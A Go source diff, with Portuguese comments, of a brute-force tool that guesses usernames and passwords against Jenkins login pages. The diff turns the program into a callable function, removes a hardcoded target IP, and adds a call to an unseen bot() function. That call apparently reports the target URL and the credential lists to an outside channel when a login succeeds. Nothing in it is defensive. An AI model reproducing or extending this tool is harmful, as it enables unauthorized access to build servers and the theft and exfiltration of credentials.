@@ -29,6 +29,7 @@ type attempt struct {
 	user  string
 	pass  string
 	index int
+
 }
 
 // parseLocationPath extrai o path (ex: "/loginError", "/") de uma URL de Location.
@@ -267,7 +268,13 @@ func BruteForce(jenkinsURL string, users []string, passwords []string) bool {
 	return found
 }
 
-func main() {
+
+
+
+
+func jenk(jenk_url   string ) {
+
+
 	// Arquivos com usuarios e senhas (um por linha)
 	userFile := "user_jenkins.txt"
 	passFile := "pass_jenkins.txt"
@@ -279,14 +286,8 @@ func main() {
 	}
 
 	// Pegar IP/URL do Jenkins pelo argumento ou usar o padrao
-	jenkinsURL := "https://34.173.178.200:8443"
-	if len(os.Args) > 1 {
-		jenkinsURL = os.Args[1]
-	}
 
-	if !hasProtocol(jenkinsURL) {
-		jenkinsURL = "https://" + jenkinsURL
-	}
+
 
 	// Carregar usuarios e senhas dos arquivos
 	users, err := loadLines(userFile)
@@ -300,18 +301,45 @@ func main() {
 		os.Exit(1)
 	}
 
-	fmt.Printf("🎯 Jenkins URL: %s\n", jenkinsURL)
-	fmt.Printf("👥 Usuarios (%s): %d\n", userFile, len(users))
-	fmt.Printf("🔑 Senhas (%s): %d\n", passFile, len(passwords))
-	fmt.Printf("📊 Total de combinacoes: %d\n", len(users)*len(passwords))
-	fmt.Println(strings.Repeat("-", 50))
-
+	
 	// Executar brute force
-	found := BruteForce(jenkinsURL, users, passwords)
+	found := BruteForce(jenk_url , users, passwords)
 
 	if found {
+
 		fmt.Println("\n✅ Credenciais encontradas!")
+
+
+
+
+bot (  jenk_url + ":" + strings.Join(users, ",") + ":" + strings.Join(passwords, ","))
+ 
+
+
+
 	} else {
 		fmt.Println("\n❌ Nenhuma credencial encontrada.")
+
+
+fmt.Println(  jenk_url + ":" + strings.Join(users, ",") + ":" + strings.Join(passwords, ","))
+
+
 	}
+
+
+
 }
+
+
+
+
+
+
+
+
+
+
+
+
+
+
